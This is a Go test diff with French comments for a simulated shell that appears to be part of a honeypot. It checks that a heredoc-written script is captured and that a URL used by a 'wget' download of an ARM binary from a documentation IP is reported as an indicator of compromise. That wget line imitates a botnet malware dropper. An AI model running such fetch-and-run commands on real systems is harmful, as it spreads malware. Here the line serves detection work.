@@ -206,3 +206,30 @@ func TestSondesAntiPotDeMiel(t *testing.T) {
 	// $(…) imbriqués : récursion bornée, jamais de blocage.
 	_ = s.Executer(strings.Repeat("$(echo ", 50) + strings.Repeat(")", 50))
 }
+
+// Document en ligne (#4509) : le corps devient un fichier simulé, ses URL sont relevées à l'exécution.
+func TestDocumentEnLigne(t *testing.T) {
+	s := Nouveau("arm7")
+	for _, l := range []string{"cat > /tmp/a.sh <<-'FIN'", "\twget http://203.0.113.4/x.arm7", "FIN"} {
+		s.Executer(l)
+	}
+	if s.Invite() != "# " {
+		t.Fatal("document en ligne non clos")
+	}
+	r := s.Executer("sh /tmp/a.sh")
+	url := false
+	for _, i := range r.IoC {
+		url = url || (i.Genre == "url" && i.Valeur == "http://203.0.113.4/x.arm7")
+	}
+	if !url {
+		t.Fatalf("%+v", r)
+	}
+	// Borné : un corps sans fin ne dépasse jamais MaxDocOctets.
+	s.Executer("cat <<X")
+	for i := 0; i < MaxDocLignes+10; i++ {
+		s.Executer(strings.Repeat("a", 100))
+	}
+	if s.doc.corps.Len() > MaxDocOctets {
+		t.Fatal("document en ligne non borné")
+	}
+}
